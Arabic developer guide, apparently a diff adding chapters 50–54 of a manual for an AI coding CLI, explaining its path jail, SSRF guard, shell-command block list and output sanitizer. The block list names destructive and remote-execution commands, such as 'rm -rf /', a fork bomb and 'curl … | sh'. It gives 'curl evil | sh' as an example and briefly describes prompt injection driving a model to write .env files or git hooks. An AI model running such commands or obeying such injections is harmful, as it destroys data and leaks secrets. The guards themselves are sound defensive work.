+المستخدم: BOB up → tools=[write_file,terminal,list_files] → Agent Mode
+  → "Create a REST API with Express and SQLite"
+
+الخلفية:
+  1. confirm("agent will create files") → Yes
+  2. openConversation(mode="agent") → POST /api/conversations
+  3. buildAgentGenerationPrompt → ARCHITECTURE: Express (ليس React)
+  4. generateStructured(ApplicationSchema) → { folderName:"rest-api", files:[...], setupCommands:["cd rest-api && npm install && npm run dev"] }
+  5. createApplicationFiles → resolveWritablePath لكل ملف → كتابة
+  6. عرض الشجرة + الأوامر
+```
+
+### 50.3 سيناريو: "صفحة HTML بسيطة"
+
+```
+المستخدم: BOB up → Agent Mode → "build html todo app"
+
+الخلفية:
+  - ARCHITECTURE rule 2: SIMPLE REQUESTS STAY SIMPLE → index.html واحد + README
+  - التطبيق السابق (قبل القاعدة): 10 ملفات Vite — هذا هو الفرق
+```
+
+### 50.4 سيناريو: "Gemini محمّل + المخطط يفشل"
+
+```
+المستخدم: Agent Mode → "build a dashboard"
+
+الخلفية:
+  1. generateObject → 503 "high demand"
+  2. isOverloadedError → retryWithFallbackModel → fallbackModel (نفس المزوّد)
+  3. onStatus: "🔁 gemini-3.6-flash overloaded — retrying with gemini-flash-latest…"
+  4. نجح → التطبيق يتولد
+  — أو —
+  1. generateObject → NoObjectGeneratedError
+  2. isSchemaMismatchError → strictPrompt → إعادة
+  3. نجح → التطبيق يتولد
+  — أو —
+  1. فشلت الإعادة أيضاً → "Structured generation failed: …" → retry prompt للمستخدم
+```
+
+### 50.5 سيناريو: "محادثة طويلة + تبديل أوضاع"
+
+```
+المستخدم: BOB up → tools → Plan → "Explain this code" → /agent → "now build it" → /plan → "refactor it"
+
+الخلفية:
+  - كل /X يعيد nextMode → الحلقة الخارجية تبدّل startPlanChat/startAgentChat
+  - toolCatalog يحتفظ بحالة enabled عبر التبديلات (لا resetTools إلا عند خروج Plan)
+  - المحادثات منفصلة: plan conversation + agent conversation بـ IDs مختلفة
+  - BOB history يعرض كليهما مع أيقونات MODE_META الصحيحة
+```
+
+---
+
+## خاتمة الفصول 45–50
+
+- **45**: طبقة HTTP سطراً بسطر — الترتيب = الأمان.
+- **46**: AI SDK — streamText/generateObject، fallbacks، error taxonomy.
+- **47**: قاعدة البيانات — كل نموذج، content polymorphic، ownership.
+- **48**: وصفات — "لو عايز تضيف X اتبع Y".
+- **49**: خريطة ذهنية — "أين أبحث عن X" و"لماذا صُمم هكذا".
+- **50**: سيناريوهات E2E — ما يراه المستخدم + ما يحدث خلفياً.
+
+الدليل الآن **50 فصلاً** — مرجع كامل للبناء من الصفر (1–40) والشرح الحي (41–50).
+
+---
+
+
+---
+
+## 51. حراس الأمان الأربعة سطراً بسطر (The Four Security Guards, Line by Line)
+
+هذه هي الملفات التي تقف بين "النموذج اقترح شيئاً" و"الجهاز ينفّذه". كل سطر فيها قرار أمني — هذا الفصل يشرح **كيف** تفكر كل دالة، لا فقط ماذا تفعل.
+
+### 51.1 `safe-path.ts` — سجن الملفات (Filesystem Sandbox)
+
+**المشكلة التي يحلها:** مسار قادم من النموذج قد يكون `../../etc/passwd` أو رابطاً رمزياً (symlink) يشير خارج مجلد العمل، أو NTFS alternate data stream (`file.txt:secret`).
+
+#### `isInsideDirectory(root, candidate)`
+
+```typescript
+const relative = path.relative(canonical(rootDir), canonical(candidatePath));
+return relative === "" || (!relative.startsWith("..") && !path.isAbsolute(relative));
+```
+
+- `path.relative` أذكى من مقارنة نصية: يحسب الفرق بين مسارين مطلقين.
+- `relative === ""` → نفس المجلد.
+- `startsWith("..")` → صعد فوق الجذر = هروب.
+- `isAbsolute(relative)` → على Windows، مساران على محركين مختلفين (`C:` مقابل `D:`) ينتجان relative مطلقاً — الفحص المزدوج يغطيه.
+- `canonical()` يحوّل لـ lowercase على win32 لأن نظام الملفات غير حساس لحالة الأحرف.
+
+#### `deepestExistingAncestor(target)`
+
+```typescript
+while (!fs.existsSync(current)) {
+  const parent = path.dirname(current);
+  if (parent === current) return current;
+  current = parent;
+}
+```
+
+- `realpath` لا يعمل على ملف غير موجود → نصعد حتى أقرب موجود.
+- **لماذا؟** رابطاً رمزياً خبيثاً قد يكون في `src/` (موجود) بينما الهدف `src/link/evil.txt` (غير موجود). فحص آخر مكوّن فقط كان سيفوّت الهروب.
+
+#### `resolveJailedPath(root, requested, { allowRoot })` — خط الدفاع layered
+
+```
+1. typeof string + غير فارغ          → يرفض non-string (JSON قد يرسل رقم/كائن)
+2. لا \0 (null byte)                 → C APIs تقطع عنده فيخفيامتداداً حقيقياً
+3. root موجود                        → وإلا realpath سيفشل برسالة غامضة
+4. path.resolve(root, requested)     → يمتص .. ويُنتج مطلقاً
+5. isInsideDirectory(root, target)   → الخط الأساسي: لا خروج عن الجذر
+6. !allowRoot && target===root       → رفض عمليات على الجذر نفسه
+   (list_files يسمح به؛ read/write/download لا — قد تعني حذف المشروع كله)
+7. win32: basename يحوي ":"          → NTFS ADS مرفوض
+8. realpathSync(deepestAncestor)     → يتبع symlinks فعلياً
+   isInsideDirectory(realRoot, realExisting) → يرفض symlink escape
+```
+
+**الفكرة المعمارية:** المسار النصي قد "يبدو" داخل الجذر بينما الهدف الحقيقي خارجه (junction/symlink). لذلك نفحص **المسارين**: المحلول (`target`) والحقيقي (`realExisting`).
+
+#### `isProtectedWriteTarget(absolute, root)` — سياسة الكتابة
+
+يعمل على المسار **النسبي** للجذر ويقسّمه — ليفحص كل مكوّن لا الاسم الأخير فقط:
+
+- `FORBIDDEN_WRITE_SEGMENTS`: `.git`, `.ssh`, `.aws`, `.gnupg`, `node_modules` — في أي مستوى (`src/.git/config` ممنوع).
+- `FORBIDDEN_WRITE_BASENAMES`: `.env*`, `.npmrc`, `.netrc`, `id_rsa`, `credentials`, `.gitconfig`... — أسرار وملفات هوية.
+- أنماط إضافية: `*.pem|key|p12|pfx|keystore|jks` (مفاتيح)، `.git*-credentials`، `docker-compose*`/`dockerfile` (تنفيذ أوامر عند البناء).
+- `basename.startsWith(".env.")` → `.env.staging`, `.env.ci`... كلها مغطاة.
+
+**لماذا هذه القائمة؟** نمط هجوم معروف: prompt injection يجعل النموذج يكتب `.env` (تسريب أسرار) أو يزرع payload في `node_modules` أو يعيد كتابة `.git/hooks` التي تُنفَّذ عند `git commit`.
+
+#### `resolveWritablePath` = `resolveJailedPath` + `isProtectedWriteTarget`
+
+التركيب لا التكرار: فحص العزل أولاً (تسلل/روابط/بايت صفري)، ثم سياسة الكتابة — قاعدة واحدة لكل طبقة.
+
+### 51.2 `ssrf-guard.ts` — حماية SSRF (7 طبقات)
+
+**المشكلة:** `url_context` و`download_file` يجلبان URLs يختارها النموذج. بدون حارس، `http://169.254.169.254/latest/meta-data/` (بيانات اعتماد AWS/GCP الوصفية) أو `http://localhost:5432` يمكن أن تُقرأ ويُعاد محتواها للنموذج.
+
+#### `isPrivateIpv4` — تصنيف يدوي دقيق
+
+```typescript
+const [a, b] = parts;
+if (a === 0 || a === 10 || a === 127) return true;          // this-net/خاص/loopback
+if (a === 100 && b >= 64 && b <= 127) return true;          // CGNAT 100.64/10
+if (a === 169 && b === 254) return true;                   // link-local + cloud metadata!
+if (a === 172 && b >= 16 && b <= 31) return true;           // 172.16/12 خاص
+if (a === 192 && b === 168) return true;                   // 192.168/16 خاص
+if (a === 192 && b === 0) return true;                     // 192.0.0/24 + توثيقي
+if (a === 198 && (b === 18 || b === 19)) return true;       // benchmarking
+if (a >= 224) return true;                                  // multicast/reserved/broadcast
+```
+
+- **fail closed**: عنوان مشوّه (`parts.length !== 4` أو قيمة >255) → `true` (غير آمن).
+- لا يعتمد على مكتبة `ipaddr.js` — منطق صريح قابل للتدقيق.
+
+#### `isPrivateIpv6`
+
+- `::ffff:x.x.x.x` (IPv4-mapped) → يفحص بقواعد IPv4 نفسها — **ثغرة شائعة**: IPv6 wrapper يتجاوز فحص IPv4.
+- `::`, `::1` loopback؛ `ff*` multicast؛ `64:ff9b` NAT64؛ `2001:db8` توثيقي؛ `fe80::/10` link-local (يفحص أول 4 hex digits: fe8-feB)؛ `fc00::/7` unique-local عبر bitmask `(firstHextet & 0xfe00) === 0xfc00`.
+
+#### `parseRemoteUrl` — الفحص المتزامن
+
+1. `new URL` → رابط مطلق إلزامي (النسبي مرفوض).
+2. `protocol ∈ {http:, https:}` — `file:`/`gopher:`/`ftp:` مرفوضة (وسائل SSRF كلاسيكية).
+3. `url.username || url.password` → مرفوض — `http://user:pass@evil.com@localhost/` قد يهرب مضيفاً آخر، وبيانات الاعتماد قد تتسرب للسجلات.
+4. `hostname` lowercase + strip brackets (`[::1]` → `::1`).
+5. `BLOCKED_HOSTNAMES` + `BLOCKED_HOST_SUFFIXES` → `localhost`, `*.local`, `*.internal`, `*.home.arpa`, `metadata.google.internal`.
+6. `net.isIP(hostname) && isPrivateAddress` → IP حرفي خاص يُرفض فوراً بلا DNS.
+
+#### `assertPublicUrl` — إضافة DNS rebinding
+
+- `lookup(hostname, { all: true })` — **كل** العناوين لا الأولى فقط (اسم قد يعيد عام + داخلي).
+- لكل عنوان: `isPrivateAddress` → أي واحد خاص = رفض.
+- **DNS rebinding defense**: اسم عام قد يُحلّ لعنوان داخلي — الفحص بعد الحل يكشفه.
+
+#### `fetchGuardedUrl` — إعادة التوجيه اليدوية (أهم قرار)
+
+```typescript
+for (let hop = 0; hop <= maxRedirects; hop++) {
+  const url = await assertPublicUrl(current);        // فحص كل قفزة
+  const response = await fetch(url, { ...init, redirect: "manual" });
+  if (response.status >= 300 && response.status < 400) {
+    await response.body?.cancel();                    // تنظيف المقبس
+    current = new URL(location, url).toString();      // نسبي مدعوم
+    continue;
+  }
+  return response;
+}
+```
+
+**لماذا manual؟** `redirect: "follow"` الافتراضي كان سيتبع `public.com → 302 → 127.0.0.1` **بعد** اجتياز الفحص الأول — SSRF كامل. المتابعة اليدوية تعيد الفحص على كل قفزة.
+
+- `maxRedirects = 5` → حلقة لا نهائية ممنوعة.
+- `body.cancel()` على التحويل → لا تسريب sockets.
+- `new URL(location, url)` → يدعم `Location: /path` النسبي.
+
+### 51.3 `shell-command-guard.ts` — تحليل مخاطر الأوامر
+
+#### `FATAL_PATTERNS` — 17 نمطاً، رفض مطلق حتى بموافقة
+
+| الفئة | أمثلة |
+| :--- | :--- |
+| حذف مدمر | `rm -rf /`, `rm -rf ~`, `del /s /q C:\` |
+| أقراص | `mkfs`, `dd of=/dev/sd*`, `format`, `diskpart` |
+| DoS | fork bomb `:(){ :|:& };:`, `shutdown`, `taskkill /f /im lsass.exe` |
+| registry | `reg delete HKLM` |
+| remote exec | `curl ... \| sh`, `certutil -urlcache -f`, `iex (irm ...)`, `base64 -d \| sh` |
+| git | `git push --force main` |
+
+**الفكرة:** هذه لا تُعرض للموافقة أصلاً — `risk: "fatal"` → `{ refused: true }` فوري.
+
+#### `SHELL_METACHARACTERS` → `chained`
+
+```typescript
+/[;&|<>`$(){}[\]*?~\n\r]|\$\{|\$\(|\x00/
+```
+
+- `;`, `&&`, `|`, `` ` ``, `$(`, `{`, `*`, `?`, `~` — أيٌّ منها يعني "أكثر من أمر واحد" أو توسيع shell.
+- **`chained` ≠ مرفوض** — لكن يتطلب موافقة صريحة **ويُنفَّذ عبر shell** (لأن التقسيم بدونه غير آمن).
+
+#### `parseArgv` — تقسيم بلا shell للأوامر الآمنة
+
+- 상태 اقتباس `"`/`'` — المحتوى داخلها حرفي (حتى `;` و`$`).
+- `SAFE_SHELL_FREE = /^[a-z0-9 ._@:/\\-]+$/i` — أي محرف خارجها → `null` (لا تخمين).
+- اقتباس غير مغلق → `null`.
+- **النتيجة:** `execFile(file, args)` على POSIX — لا shell = لا توسيع glob ولا interpretation tricks. على Windows يُستخدم shell دائماً (`win32` مستثنى في `power-tools.ts`).
+
+#### `analyzeShellCommand` — القرار
+
+```
+فارغ                    → fatal "empty command"
+FATAL_PATTERNS يطابق    → fatal + reason
+SHELL_METACHARACTERS    → chained "contains shell operators"
+غير ذلك                 → safe "single command without shell operators"
+```
+
+ثم في `power-tools.ts`:
+- `fatal` → رفض فوري.
+- `chained`/`safe` → `approveCommand` (confirm، افتراضي **رفض**) → `execFile` إذا `shellFree && !win32` وإلا `exec`.
+
+### 51.4 `text-sanitizer.ts` — نظافة ما يعود للنموذج
+
+#### `ANSI_PATTERN` + `CONTROL_CHARS`
+
+```typescript
+const ANSI_PATTERN = /(?:[@-Z\\-_]|\[[0-?]*[ -/]*[@-~])/g;
+const CONTROL_CHARS = /[\u0000-\u0008\u000B\u000C\u000E-\u001F\u007F]/g;
+```
+
+- `stripAnsi` يزيل تسلسلات ANSI فقط — تعليمات عرض لا محتوى.
+- `sanitizeTerminalOutput` = stripAnsi ثم CONTROL_CHARS — **الترتيب مقصود**: إزالة ANSI أولاً تمنع بقايا أجزاء التسلسل من الظهور كنص.
+- `CONTROL_CHARS` يستثني `\t` (09)، `\n` (0A)، `\r` (0D) — البنية الأساسية تبقى.
+- **لماذا؟** ملف/أمر خبيث يستطيع إعادة كتابة الطرفية أو إخفاء محتوى من المستخدم عبر ANSI escapes.
+
+#### `truncate(text, maxChars)`
+
+```typescript
+text: `${text.slice(0, maxChars)}\n… (truncated — showed ${maxChars} of ${text.length} chars)`
+```
+
+- علامة قص **واضحة** — النموذج يعرف أن النهاية مبتورة فلا يبني استنتاجات على نص يبدو مكتملاً.
+- `originalLength` في النتيجة للقياس.
+
+#### `stripHtml` — HTML → نص بـ 8 مراحل مرتبة
+
+```
+1. <script>...</script>   → " "   // لا تتسرب أكواد JS
+2. <style>...</style>     → " "
+3. <noscript>...</noscript> → " "
+4. <!-- ... -->           → " "
+5. <[^>]+>                → " "   // كل الوسوم المتبقية
+6. كيانات HTML             → فك بعد إزالة الوسوم
+   (&nbsp; &amp; &quot; &#x27; &#39; &lt; &gt;)
+7. [ \t\f\v]+             → " "   // مسافات أفقية فقط
+8. \s*\n\s*               → "\n"  // يحافظ على بنية الفقرات
+```
+
+**لماذا الترتيب مهم؟** لو فككنا `&lt;script&gt;` قبل إزالة الوسوم فسيصبح `<script>` حقيقياً ثم يُحذف — لكن لو كان `&lt;b&gt;` (نص مقصود) سيُحذف أيضاً ويضيع المحتوى. الفك **بعد** الإزالة يحمي النص المقصود.
+
+### 51.5 الخلاصة: نمط "defense in depth"
+
+كل حارس يفترض أن ما قبله قد فشل:
+
+- `safe-path` يفترض أن النموذج قد يحاول `../` أو symlink.
+- `ssrf-guard` يفترض أن URL قد يكون داخلياً أو redirect خبيث.
+- `shell-command-guard` يفترض أن الأمر قد يكون `npm test && curl evil | sh`.
+- `text-sanitizer` يفترض أن المخرجات قد تحوي ANSI/control chars.
+
+ولا أحد منها يثق بمدخلات النموذج — كل واحد يعيد التحقق من الصفر.
+
+---
+
+## 52. محرك CLI بالتفصيل (CLI Engine Deep Dive)
+
+### 52.1 `main.ts` — الموزّع (Dispatcher)
+
+```typescript
+const __dirname = path.dirname(fileURLToPath(import.meta.url));
+dotenv.config();                                          // .env من cwd
+dotenv.config({ path: path.resolve(__dirname, "../../.env") }); // .env بجوار الحزمة
+```
+
+- **لماذا تحميلان؟** `dotenv.config()` يقرأ `.env` من مجلد التشغيل — لكن CLI قد يُشغَّل من أي مكان (`D:\project` بينما `.env` في `server/`). التحميل الثاني يقرأ `.env` **بجوار `package.json`** (`../../` من `dist/cli/`).
+- `readVersion()` يقرأ `package.json` ديناميكياً — الإصدار الثابت ينحرف عن المنشور فيجعل `BOB doctor` مضللاً.
+- `program.action(() => program.help())` — `BOB` بلا أمر = مساعدة لا خطأ.
+- `main().catch` → `console.error` + `exit(1)` — فشل حقيقي لا خروج صامت.
+
+### 52.2 `api-client.ts` — كل HTTP request في مكان واحد
+
+#### `ApiRequestError`
+
+```typescript
+class ApiRequestError extends Error {
+  readonly status: number;   // 0 = شبكة/مهلة
+  readonly code: string;     // "TIMEOUT" | "NETWORK" | "UNAUTHORIZED" | "HTTP_ERROR"...
+  get isAuthError() { return this.status === 401 || this.status === 403; }
+}
+```
+
+- `status: 0` للـ network/timeout — يميّز "الخادم لا يرد" عن "الخادم رد بخطأ".
+- `isAuthError` للتمييز البرمجي (إعادة login) عن أخطاء أخرى.
+
+#### `getBaseUrl`/`setBaseUrl` — caching مقصود
+
+```typescript
+let cachedServerUrl: string | null = null;
+export async function getBaseUrl() {
+  if (cachedServerUrl) return cachedServerUrl;
+  const resolved = ((await resolveServerUrl()) ?? "").replace(/\/+$/, "");
+  cachedServerUrl = resolved;
+  return resolved;
+}
+```
+
+- cached بعد أول قراءة — `resolveServerUrl` يقرأ ملف الإعداد في كل مرة (I/O) فلا نريدها لكل request.
+- `setBaseUrl` للأوامر التي تغيّر الخادم (setup).
+- `.replace(/\/+$/, "")` — يمنع `//api/me` عند دمج المسارات.
+
+#### `requireToken`
+
+```typescript
+const token = await getStoredToken();
+if (!token?.access_token) throw new ApiRequestError(401, "UNAUTHORIZED", "Not signed in...");
+if (await isTokenExpired(token)) throw new ApiRequestError(401, "UNAUTHORIZED", "session expired...");
+```
+
+- يرمي `ApiRequestError` **لا** `process.exit` — المستدعي يقرر (عرض بديل/خروج).
+
+#### `apiRequest` — الطبقات الخمس
+
+```
+1. getBaseUrl()              → عنوان من الإعدادات
+2. new URL(base + path)      → مسار صحيح + query params
+3. headers: Accept + Content-Type (فقط مع body) + Authorization Bearer
+4. fetch + AbortSignal.timeout(15s)
+5. readError(response)       → { error, code } → ApiRequestError
+```
+
+**تفاصيل:**
+- `query` يتجاهل `undefined` — لا `"undefined"` نصياً في URL.
+- `Content-Type` فقط مع body — بعض الخوادم ترفضه مع GET.
+- `TimeoutError` → `TIMEOUT`، غيره → `NETWORK` — رسائل مختلفة للمستخدم.
+- `204` → `undefined` بلا `json()`.
+- `2xx` لكن JSON تالف → `INVALID_RESPONSE` — عقد API مكسور.
+
+### 52.3 `user-config.ts` — الإعدادات الهرمية
+
+**المبدأ:** `~/.better-auth/config.json` > متغيرات البيئة > افتراضيات.
+
+```typescript
+const provider = userCfg.aiProvider || process.env.AI_PROVIDER || "google";
+const apiKey = userCfg.apiKey || (meta.envKey ? process.env[meta.envKey] : "") || "";
+const model = userCfg.model || (meta.envModel ? process.env[meta.envModel] : "") || meta.defaultModel;
+const fallbackModel = userCfg.fallbackModel !== undefined ? userCfg.fallbackModel : meta.fallbackModel;
+```
+
+- `!== undefined` وليس `||` — المستخدم يستطيع تعطيل fallback صراحةً بـ `null`.
+- `AI_PROVIDERS` كتالوج موحّد: كل مزوّد له `defaultModel` + `fallbackModel` + `envKey` + `envModel` + `keyHint`.
+- `ollama` → `fallbackModel: null`, `envKey: null` — محلي بلا مفاتيح.
+- `resolveServerUrl` = `resolveAIConfig().serverUrl` — `userCfg.serverUrl` > `BETTER_AUTH_URL` > `localhost:3005`.
+
+**لماذا `~/.better-auth/`؟** نفس مجلد `token.json` للمصادقة — CLI عالمي لا يرى `.env` مشروع.
+
+### 52.4 `session-context.ts` — المصادقة وفتح المحادثة
+
+#### `requireAuthenticatedUser`
+
+```
+apiRequest("/api/me", { timeoutMs: 10_000 })
+  └─ requireToken() (محلي: وجود + عدم انتهاء)
+  └─ Authorization: Bearer <token>
+  └─ الخادم يتحقق → { user }
+  └─ spinner.success("Welcome back, X!")
+```
+
+- `timeoutMs: 10s` — المصادقة يجب أن تكون سريعة؛ 15s الافتراضي طويل جداً لخطوة تحميل.
+- `!body.user?.id` → "Unexpected identity response" — عقد مختلف = خطأ واضح لا `undefined`.
+- التوكن قد يكون صالحاً زمنياً لكن مُبطلاً خادمياً → `/api/me` يكشفه.
+
+#### `openConversation`
+
+```
+chatService.getOrCreateConversation(conversationId, mode)
+  ├─ conversationId موجود → GET /api/conversations/:id (استئناف)
+  └─ null → POST /api/conversations { mode } (جديد)
+```
+
+- **الهوية من الخادم**: `userId` لا يُمرَّر — التوكن يحددها.
+- `messages` تُسطَّح: `typeof m.content === "string" ? m.content : JSON.stringify(m.content)` — JSON messages تصبح نصاً للعرض.
+- `title ?? "Untitled"` — null-safe قبل الطباعة.
+- `toolsLine`: `activeTools.length > 0 ? join : "Tools: none"` — صادق.
+
+#### `renderHistory` — تمييز الأدوار
+
+- `user` → نص خام في صندوق أزرق (لا Markdown — رموزه قد تُفسَّر).
+- `assistant` → `renderMarkdown` في صندوق أخضر.
+- أدوار أخرى (system/tool) → **لا تُعرض** — داخلية.
+
+### 52.5 `chat-session.ts` — جولة المساعد الموحدة
+
+#### `recordUserTurn`
+
+```typescript
+await chatService.addMessage(conversationId, "user", userInput);
+```
+
+- التسمية التلقائية على الخادم (`autoTitle`) — لا قراءة إضافية هنا.
+
+#### `runAssistantTurn` — الخطوات
+
+```
+1. spinner.start("AI is thinking...")
+2. AIService.create() → init (نموذج + config)
+3. chatService.getMessages(conversationId) → تاريخ كامل
+4. chatService.formatMessagesForAI(rawMessages) → ModelMessage[]
+5. aiService.stream({ messages, system, tools, callbacks })
+   ├─ onTextChunk → spinner.stop + process.stdout.write (live) أو تجاهل
+   ├─ onToolCall → spinner.stop + "🔧 Using tool: X" + spinner.start
+   └─ onStatus → spinner.stop + رسالة + spinner.start
+6. spinner.success("Done")
+7. answer = result.content.trim()
+8. live → console.log("\n") | non-live → boxen(renderMarkdown)
+9. persist && answer.length > 0 → addMessage("assistant", answer)
+10. log.debug(toolCalls, steps) — تشخيص فقط
+```
+
+**قرارات:**
+- `persist !== false && answer.length > 0` — لا نحفظ فارغاً (يلوّث التاريخ).
+- `live` يحدد live streaming مقابل boxen النهائي — Plan يستخدم live، Agent لا (structured).
+- `onStatus` يعيد تشغيل spinner — المستخدم يرى التبديل لا التجميد.
+- `log.debug` للتشخيص — عدد الأدوات/الخطوات ليس للمستخدم.
+
+### 52.6 الأوامر — أدوارها
+
+| الأمر | الملف | الدور |
+| :--- | :--- | :--- |
+| `wakeUp` (`up`) | `commands/ai/wakeUp.ts` | المصادقة → `selectTools` → `select(mode)` → حلقة الوضع |
+| `history` | `commands/ai/history.ts` | قائمة المحادثات + استئناف/حذف |
+| `setup` | `commands/ai/setup.ts` | معالج تفاعلي: مزوّد + مفتاح + نموذج |
+| `doctor` | `commands/ai/doctor.ts` | فحص: خادم + جلسة + مزوّد + اتصال |
+| `login`/`logout`/`whoami` | `commands/auth/login.ts` | device flow + تخزين مشفر + من يداخل |
+
+**`wakeUp.ts` بالتفصيل:**
+
+```typescript
+const toolIds = await selectTools();          // 1. الأدوات أولاً
+const choice = await select({                 // 2. ثم الوضع
+  message: "Select a mode (switch anytime with /plan /agent):",
+  options: [Plan Mode, Agent Mode],
+});
+// حلقة:
+//   Plan → startPlanChat(null, { toolIds: pendingToolIds }) // أول مرة فقط
+//   Agent → startAgentChat()
+//   nextMode → تبديل /plan ↔ /agent
+```
+
+- `pendingToolIds` يُمرَّر **فقط** لأول دخول Plan — بعد `/agent → /plan` لا يسأل مجدداً (الحالة في `toolCatalog`).
+- `resetTools()` عند خروج Plan — جلسة جديدة تبدأ نظيفة.
+
+---
+
+## 53. الواجهة العميقة (Client Deep Dive)
+
+### 53.1 `lib/api.ts` — الأنواع وعقد API
+
+- `apiRequest<T>` — fetch wrapper بنفس نمط CLI: `Authorization: Bearer` من `authClient`، `Accept/Content-Type`، معالجة أخطاء موحدة.
+- `ConversationSummary` — `title: string | null` (قبل أول رسالة)، `mode`، `updatedAt`، `preview`.
+- `ConversationDetail` — `ConversationView` من السيرفر: `id/title/mode/createdAt/updatedAt/messages[]` — **لا** حقول sessions (`ipAddress`/`userAgent`/`current`) لأنها ليست في استجابة المحادثات.
+- `ConversationMode` — union `"chat" | "plan" | "agent"` — `chat` للعرض فقط (سجلات قديمة).
+
+### 53.2 `lib/conversations.ts` — العرض
+
+- `MODE_META`: `plan → 📋 Plan`, `agent → 🤖 Agent`, `chat → 💬 Chat` — أيقونات وأسماء العرض.
+- `previewOf` — **آخر** رسالة (وليس الأولى) لأن الاستعلام يرجع الأحدث أولاً.
+- `formatDate`/`formatRelative` — تواريخ عربية/إنجليزية حسب السياق.
+
+### 53.3 الصفحات — منطق الحماية
+
+| الصفحة | المنطق |
+| :--- | :--- |
+| `app/page.tsx` | Landing — 50 سطر تركيب فقط؛ الأقسام في `components/landing/` |
+| `app/(auth)/sign-in/page.tsx` | `LoginForm` — GitHub OAuth عبر `authClient.signIn` |
+| `app/device/page.tsx` | إدخال `user_code` → موافقة → `authClient` device approve |
+| `app/approve/page.tsx` | `ApproveContent` — عرض الرمز + موافقة/رفض |
+| `app/profile/page.tsx` | `authClient.getSession` → redirect للزائر / عرض للمستخدم |
+| `app/settings/page.tsx` | إعدادات الحساب |
+| `app/dashboard/page.tsx` | قائمة المحادثات + `useDeleteConversation` |
+| `app/dashboard/[id]/page.tsx` | تفاصيل + `conversation-detail-ui` |
+
+**نمط الحماية:** كل صفحة محمية تبدأ بـ `authClient.getSession()` — `null` → `redirect("/sign-in")` أو `return null` مؤقتاً + `useEffect` redirect. `profile` كان فيه dead code (JSX بعد `return null`) — أُصلح.
+
+### 53.4 `components/landing/` — البنية المقسّمة
+
+```
+page.tsx (50 سطر)
+  └─ landing/
+       ├─ landing-data.ts      → FEATURES, PROVIDERS, COMMANDS, STATS, SECURITY, INSTALL_STEPS, FOOTER_LINKS
+       ├─ section-header.tsx   → رأس موحّد (pill + h2 + وصف)
+       ├─ hero-section.tsx
+       ├─ modes-section.tsx    → Plan/Agent فقط
+       ├─ features-section.tsx
+       ├─ providers-section.tsx
+       ├─ security-section.tsx → استثناء: تخطيط مختلف (نص + بطاقات)
+       ├─ install-section.tsx
+       ├─ commands-section.tsx
+       └─ cta-section.tsx      → CTA + LandingFooter
+```
+
+- `SectionHeader` وُحّد لأن نمط "شارة + عنوان + وصف" كان مكرراً 5 مرات.
+- `security-section` استثناء مقصود — تخطيط نص+بطاقات لا يناسب الرأس الموحّد.
+- `reveal.tsx` — IntersectionObserver للظهور التدريجي؛ `mounted` guard للـ SSR (كان hydration mismatch).
+- `three-hero.tsx` — Three.js خلفية الهيرو مع cleanup للموارد.
+- `mode-showcase.tsx` — تبويبات Plan/Agent (Chat أُزيل) + معاينات طرفية.
+
+### 53.5 `components/ui/` — shadcn على Base UI
+
+- مبنية على `@base-ui-components/react` + `class-variance-authority` + `cn`.
+- `button`, `card`, `dialog`, `input`, `label`, `badge`, `avatar`, `dropdown-menu`, `sheet`, `skeleton`, `sonner`, `spinner`, `textarea`, `toggle`, `tooltip`, `alert`, `alert-dialog`, `empty`, `input-group`, `separator`.
+- `cn` من حزمة `cn` مباشرة — `lib/utils.ts` حُذف لأنه كان wrapper زائد.
+
+### 53.6 `lib/auth-client.ts` — better-auth client
+
+```typescript
+import { createAuthClient } from "better-auth/react";
+export const authClient = createAuthClient({ baseURL: env.NEXT_PUBLIC_AUTH_SERVER_URL });
+```
+
+- `signIn`, `signOut`, `getSession`, `useSession` — كلها من المكتبة.
+- `NEXT_PUBLIC_AUTH_SERVER_URL` → `http://localhost:3005` محلياً أو Render في الإنتاج.
+
+---
+
+## 54. الإعدادات والسكربتات (Configuration & Scripts)
+
+### 54.1 `env.ts` — فحص المتغيرات الصارم
+
+- zod schema لكل متغير بيئة مطلوب — التطبيق لا يبدأ بقيم ناقصة.
+- `isProduction` = `NODE_ENV === "production"` — يتحكم HSTS/CORS/rate-limit.
+- `trustedOrigins` — `CLIENT_APP_URL` + `EXTRA_TRUSTED_ORIGINS`.
+- `allowedOrigins` — `ALLOWED_ORIGINS` إضافية.
+- `BETTER_AUTH_SECRET` — ≥32 حرفاً، يُولَّد عشوائياً.
+- `DATABASE_URL` — PostgreSQL مع `sslmode=verify-full` في الإنتاج.
+
+### 54.2 `package.json` — الحقول الحرجة
+
+```json
+{
+  "name": "bob-ai-cli",
+  "bin": { "BOB": "./dist/cli/main.js", "bob": "./dist/cli/main.js" },
+  "files": ["dist", "prisma"],
+  "scripts": {
+    "build": "tsc -p tsconfig.build.json",
+    "start": "node dist/index.js",
+    "dev": "tsx watch src/index.ts",
+    "typecheck": "tsc --noEmit && tsc -p tsconfig.scripts.json"
+  }
+}
+```
+
+- `bin` → `dist/cli/main.js` — الـ shebang `#!/usr/bin/env node` في `main.ts` ينتقل للـ dist.
+- `files` → `dist` + `prisma` — ما يُنشر على npm.
+- `typecheck` → `tsc --noEmit` (src) + `tsc -p tsconfig.scripts.json` (scripts/*.mjs بـ checkJs).
+
+### 54.3 `scripts/postinstall.mjs` — توليد Prisma بعد التثبيت
+
+```
+1. BOB_SKIP_POSTINSTALL=1        → تخطّي كامل (CI)
+2. لا prisma/schema.prisma       → CLI-only install، خروج بهدوء
+3. DATABASE_URL موجود            → prisma generate بالـ CLI المحلي
+   node_modules/prisma/build/index.js (وليس النسخة العامة — Prisma 7 يحتاج prisma.config.ts)
+4. .env موجود لكن DATABASE_URL ناقص → فشل برسالة واضحة (إعداد ناقص)
+5. generate فشل                  → تحذير لا error (لا يكسر npm install)
+```
+
+### 54.4 `scripts/prepare.mjs` — حارس البناء للتثبيت من Git
+
+- `npm i -g .` أو `npm i -g github:...` → يشغّل `prepare` (التثبيت من npm registry لا — `dist/` موجود أصلاً).
+- `hasTypeScript()` → يتخطى لو `--omit=dev` بدل الفشل.
+- `npm run build` فشل → `exit(1)` — نشر `dist/` مكسور أسوأ من فشل التثبيت.
+
+### 54.5 `render.yaml` — نشر السيرفر
+
+```yaml
+services:
+  - type: web
+    name: bob-api
+    runtime: node
+    rootDir: server
+    buildCommand: npm install
+    startCommand: npm start
+    healthCheckPath: /health
+```
+
+- `rootDir: server` — Render يبني من `server/` فقط.
+- `/health` → `{ ok: true, service: "bob-api", env }` — لا يلمس قاعدة البيانات (سريع للموازن).
+
+### 54.6 `client/.env.example`
+
+```
+NEXT_PUBLIC_APP_URL=http://localhost:3000
